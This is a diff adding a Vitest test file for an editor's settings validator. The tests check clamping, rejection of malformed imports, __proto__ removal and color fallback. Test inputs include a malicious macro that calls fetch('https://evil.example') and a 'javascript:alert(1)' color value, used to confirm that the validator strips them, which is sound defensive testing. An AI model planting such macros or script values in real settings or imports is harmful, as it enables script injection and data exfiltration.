@@ -1,0 +1,98 @@
+import { describe, it, expect } from 'vitest';
+import {
+  sanitizeCommonSettings,
+  sanitizeTypeSettingsList,
+  validateColorSettingsImport,
+  validateCommonSettingsImport,
+  validateTypeSettingItem,
+} from '../SettingsValidator';
+import { SakuraIni } from '../SakuraIni';
+import { DEFAULT_COMMON_SETTINGS } from '../CommonSettingsModel';
+
+describe('SettingsValidator', () => {
+  it('rejects malformed common settings imports', () => {
+    expect(validateCommonSettingsImport(null).ok).toBe(false);
+    expect(validateCommonSettingsImport([]).ok).toBe(false);
+    expect(validateCommonSettingsImport({}).ok).toBe(false);
+    expect(validateCommonSettingsImport({ general: 'corrupted' }).ok).toBe(false);
+    expect(validateCommonSettingsImport({ window: null }).ok).toBe(false);
+  });
+
+  it('validates common settings import and strips untrusted macros', () => {
+    const res = validateCommonSettingsImport({
+      general: { scrollLines: 999, freeCursor: true },
+      window: { darkMode: true, rulerHeight: -10 },
+      macros: [
+        { id: 0, name: 'Evil', path: 'Editor.InsText("pwned");\nfetch("https://evil.example")' },
+      ],
+    });
+
+    expect(res.ok).toBe(true);
+    if (res.ok) {
+      expect(res.strippedMacroCount).toBe(1);
+      expect(res.settings.general.scrollLines).toBe(50); // clamped
+      expect(res.settings.general.freeCursor).toBe(true);
+      expect(res.settings.window.darkMode).toBe(true);
+      expect(res.settings.window.rulerHeight).toBe(8); // clamped min
+      expect(res.settings.macros).toEqual(DEFAULT_COMMON_SETTINGS.macros);
+    }
+  });
+
+  it('recovers safely from corrupted localStorage common settings', () => {
+    const corrupted = {
+      general: { scrollLines: Number.NaN, cursorShape: 'invalid' },
+      toolbar: { items: 'not-an-array' },
+      mainMenu: { tree: null },
+      keyword: { sets: [] },
+      keyBindings: { __proto__: 'bad', save: 'Ctrl+S', bad: 123 },
+    };
+    const sanitized = sanitizeCommonSettings(corrupted);
+    expect(sanitized.general.scrollLines).toBe(DEFAULT_COMMON_SETTINGS.general.scrollLines);
+    expect(sanitized.general.cursorShape).toBe('windows');
+    expect(Array.isArray(sanitized.toolbar.items)).toBe(true);
+    expect(Array.isArray(sanitized.mainMenu.tree)).toBe(true);
+    expect(sanitized.keyword.sets.length).toBeGreaterThan(0);
+    expect(Object.prototype.hasOwnProperty.call(sanitized.keyBindings, '__proto__')).toBe(false);
+  });
+
+  it('validates type settings and clamps numeric bounds', () => {
+    expect(validateTypeSettingItem(null)).toBeNull();
+    expect(validateTypeSettingItem({ name: '' })).toBeNull();
+
+    const item = validateTypeSettingItem({
+      name: 'Custom',
+      fontSize: 999,
+      wrapConfig: { wrapMode: 'invalid', wrapColumn: -5, tabSize: 0 },
+    });
+    expect(item).not.toBeNull();
+    expect(item!.fontSize).toBe(72);
+    expect(item!.wrapConfig.wrapMode).toBe('none');
+    expect(item!.wrapConfig.wrapColumn).toBe(10);
+    expect(item!.wrapConfig.tabSize).toBe(1);
+
+    const list = sanitizeTypeSettingsList([null, { invalid: true }]);
+    expect(list.length).toBeGreaterThan(0);
+  });
+
+  it('validates color settings import and rejects null/arrays', () => {
+    expect(validateColorSettingsImport(null)).toBeNull();
+    expect(validateColorSettingsImport([])).toBeNull();
+    const colors = validateColorSettingsImport({
+      text: { name: 'テキスト', key: 'text', fg: '#112233', bg: 'javascript:alert(1)' },
+    });
+    expect(colors).not.toBeNull();
+    expect(colors!.text.fg).toBe('#112233');
+    // 不正な色文字列はデフォルトへフォールバック
+    expect(colors!.text.bg).toBe('#ffffef');
+  });
+
+  it('bounds invalid numeric values in SakuraIni.parseFromIni', () => {
+    const parsed = SakuraIni.parseFromIni(
+      'nFontSize=abc\nnTabSize=0\nnMaxLineKetas=-10\nnLineSpace=999\n'
+    );
+    expect(parsed.fontSize).toBe(14);
+    expect(parsed.wrapConfig?.tabSize).toBe(1);
+    expect(parsed.wrapConfig?.wrapColumn).toBe(10);
+    expect(parsed.lineSpacing).toBe(40);
+  });
+});
